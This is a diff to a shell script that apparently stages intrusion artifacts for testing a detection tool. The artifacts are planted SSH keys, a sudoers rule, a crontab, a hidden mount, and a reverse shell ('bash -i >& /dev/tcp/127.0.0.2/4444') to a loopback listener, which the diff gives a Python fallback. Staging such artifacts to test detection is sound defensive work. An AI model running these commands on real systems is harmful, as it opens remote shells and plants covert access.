@@ -28,6 +28,7 @@ setup) # what an ordinary host has, and an editor that deletes the marked lines
   install -d -m 700 -o deploy -g deploy /home/deploy/.ssh
   [ -s /home/deploy/.ssh/authorized_keys ] || { ssh-keygen -q -t ed25519 -N '' -C mine -f /var/tmp/dk-k1; cat /var/tmp/dk-k1.pub > /home/deploy/.ssh/authorized_keys; rm -f /var/tmp/dk-k1 /var/tmp/dk-k1.pub; }
   chown deploy: /home/deploy/.ssh/authorized_keys; chmod 600 /home/deploy/.ssh/authorized_keys
+  [ -s /home/deploy/.bashrc ] || { echo '# mine' > /home/deploy/.bashrc; chown deploy: /home/deploy/.bashrc; } # Alpine makes none, and sudoedit asks before it empties a file
   echo 'deploy ALL=(root) /usr/bin/id' > /etc/sudoers.d/dk-deploy; chmod 440 /etc/sudoers.d/dk-deploy
   echo '5 5 * * * /bin/true' | crontab -u deploy -
   rm -rf /root/driftkey-evidence; exit 0 ;;
@@ -218,7 +219,11 @@ hidden-mount) case $verb in
   clean) while p=$(awk '/dk-empty/ {print $5; exit}' /proc/self/mountinfo); [ -n "$p" ]; do umount "$p" || break; done; pkill -f dk-hid; rmdir /tmp/.dk-empty ;;
   esac ;;
 reverse-shell) case $verb in
-  plant) mkfifo -m 600 /tmp/.dk-nc; setsid nohup nc -lk 127.0.0.2 4444 <>/tmp/.dk-nc >/dev/null 2>&1 & sleep 1; start bash -c 'bash -i >& /dev/tcp/127.0.0.2/4444 0>&1' ;;
+  plant) if command -v nc >/dev/null; then mkfifo -m 600 /tmp/.dk-nc; setsid nohup nc -lk 127.0.0.2 4444 <>/tmp/.dk-nc >/dev/null 2>&1 & sleep 1
+    else start python3 -c 'import socket # Red Hat has no nc
+s = socket.socket(); s.setsockopt(1, 2, 1); s.bind(("127.0.0.2", 4444)); s.listen(); held = []
+while True: held.append(s.accept())'; fi
+    start bash -c 'bash -i >& /dev/tcp/127.0.0.2/4444 0>&1' ;;
   check) deny runs '^bash -i'; kept 127.0.0.2:4444; want sh -c "ls $save | grep -q program-" ;;
   clean) pkill -f '127.0.0.2'; rm -f /tmp/.dk-nc ;;
   esac ;;
